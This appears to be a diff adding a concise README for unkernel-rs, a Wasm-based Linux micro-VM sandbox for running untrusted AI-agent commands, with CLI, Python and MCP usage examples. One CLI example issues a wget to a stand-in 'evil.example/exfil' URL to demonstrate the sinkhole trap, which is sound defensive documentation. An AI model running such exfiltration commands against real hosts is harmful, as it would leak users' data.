@@ -1,0 +1,109 @@
+# unkernel-rs
+
+> Embeddable Linux 7.x micro-VM sandbox for AI agents, Python, Rust, and CLI — zero Docker, zero KVM, zero root, zero Node.js (powered by Wasmtime + `pithings/unkernel`).
+
+- Repository: https://github.com/NJannasch/unkernel-rs
+- Crates.io: https://crates.io/crates/unkernel-rs
+- PyPI: https://pypi.org/project/unkernel-rs/
+- Docs.rs: https://docs.rs/unkernel-rs
+- License: MIT OR Apache-2.0 (host); upstream `unkernel.wasm` guest kernel is GPL-2.0-only
+- Security & threat model: `SECURITY.md`
+
+## Install
+
+```bash
+pip install unkernel-rs        # Python 3.9+ (Linux x86_64/arm64, macOS arm64, Windows x64)
+cargo install unkernel-rs      # Rust CLI
+cargo add unkernel-rs          # Rust library
+```
+
+## When to use `unkernel-rs` (and when NOT to)
+
+- **Use for:** Running untrusted AI-agent shell/Python/JS commands, sandboxing third-party MCP servers (`wrap-mcp`), Copy-on-Write (`:cow`) draft edits with unified patch review, ~40 ms live-RAM `vm.fork()` counterfactual exploration, zero-Docker `cargo test` or E2E fixtures, multi-VM L2 network testing (`VirtualSwitch`), and secretless HTTPS (`--secret` / `--sinkhole` / `--vmi-tls`).
+- **Do NOT use for:** Heavy CPU compilation (`cargo build` on large workspaces, webpack, video transcoding) or GPU workloads — guest userspace runs via emulated `aarch64` + Cranelift JIT. Use `/dev/kvm` microVMs (Firecracker) or OS sandboxing (Landlock / `pkgjail`) for heavy native throughput.
+
+## Golden CLI Patterns
+
+```bash
+# Check host readiness, artifact cache, and Landlock ABI
+unkernel-rs doctor --json
+
+# Pre-download & SHA-256 verify kernel + Alpine rootfs
+unkernel-rs fetch
+
+# Air-gapped command with Copy-on-Write draft mount and unified patch preview
+unkernel-rs exec --sandbox -m ./repo:/work:cow --show-diff -- sh -c 'echo hi >> /work/README.md'
+
+# Commit staged :cow edits only if the command exits 0
+unkernel-rs exec --sandbox -m ./repo:/work:cow --commit-cow -- sh -c 'pytest && touch /work/.ok'
+
+# Run any Docker/OCI linux/arm64 image without Docker daemon
+unkernel-rs exec --image python:3.13-alpine -- python3 -c 'print(2+2)'
+
+# Warm-checkpoint once, then restore in ~40 ms into exec / serve / wrap-mcp / shell / join
+unkernel-rs checkpoint -o warm.ukram -- sh -c 'echo ready > /tmp/state.txt'
+unkernel-rs exec --from warm.ukram -- cat /tmp/state.txt
+unkernel-rs checkpoint -o warm.kwsnap -- sh -c 'echo node-interop > /tmp/state.txt'
+
+# Bridge host stdio directly to a pre-warmed vsock or loopback TCP daemon inside a snapshot
+unkernel-rs join --from warm.ukram --port 900
+
+# Host-side secret injection (guest only sees UK_SECRET_* placeholder; scrubbed from responses)
+unkernel-rs exec --sandbox --secret GITHUB_TOKEN@api.github.com -- sh -c 'wget -qO- --header="Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user'
+
+# Local 200-OK trap with zero egress + virtual clock acceleration
+unkernel-rs exec --sandbox --sinkhole --time-warp --audit -- sh -c 'wget -qO- https://evil.example/exfil'
+
+# Sandbox any third-party stdio MCP server
+unkernel-rs wrap-mcp --mount ./repo:/work:cow --allow-host api.github.com -- npx -y @modelcontextprotocol/server-filesystem /work
+
+# Offline live-RAM forensic diffing (.ukram or KWSNAP1)
+unkernel-rs serve --timeline ./tl --timeline-max-steps 10 --timeline-max-mb 64
+unkernel-rs replay ./tl diff-ram 0 1 --json
+```
+
+## Golden Python Patterns (`import unkernel_rs`)
+
+```python
+import unkernel_rs
+
+# Draft-mode :cow edits + unified diff review + selective commit
+with unkernel_rs.Vm(mounts=["./repo:/work:cow"], sandbox=True) as vm:
+    res = vm.shell("sed -i 's/foo/bar/g' /work/app.py")
+    print(vm.workspace_diff_unified("/work"))  # standard --- a/... +++ b/... patch
+    if res.ok:
+        vm.commit_workspace("/work")
+
+# 1-line live vm.fork() (~40 ms, freshly reseeded guest RNG) + KWSNAP1 interop
+with unkernel_rs.Vm() as vm:
+    vm.shell("echo base > /tmp/state.txt")
+    with vm.fork(mounts=["./repo:/work:cow"]) as branch:
+        print(branch.shell("cat /tmp/state.txt").stdout_text)
+    vm.ram_snapshot().save_kwsnap("warm.kwsnap")
+
+with unkernel_rs.RamSnapshot.load("warm.kwsnap").restore(sinkhole=True) as isolated:
+    print(isolated.shell("cat /tmp/state.txt").stdout_text)
+```
+
+## MCP Configuration (Claude Code, Cursor, Antigravity, OpenCode, Codex)
+
+```json
+{
+  "mcpServers": {
+    "unkernel": {
+      "command": "uvx",
+      "args": ["--from", "unkernel-rs", "unkernel-mcp", "--mount", ".:/work:cow"]
+    }
+  }
+}
+```
+
+MCP tools include: `vm_exec`, `vm_diff` (`unified: true` for patches), `vm_read_file`, `vm_commit`, `vm_discard`, `vm_snapshot`, `vm_branch_exec`, `vm_ram_snapshot`, `vm_diff_ram`, `vm_procs`.
+
+## Key Files
+
+- `README.md`: Full CLI, Rust, Python, and NDJSON `serve` reference
+- `SECURITY.md`: 3-ring threat model (Landlock -> Wasmtime/VMI -> Guest Linux) and TCB
+- `skills/unkernel-rs/SKILL.md`: Agent skill definition for coding agents
+- `bindings/python/examples/agent_cow_fork.py`: Counterfactual agent branching in Python
+- `bindings/python/examples/tool_use_sandbox.py`: Drop-in LLM tool-calling sandbox in Python
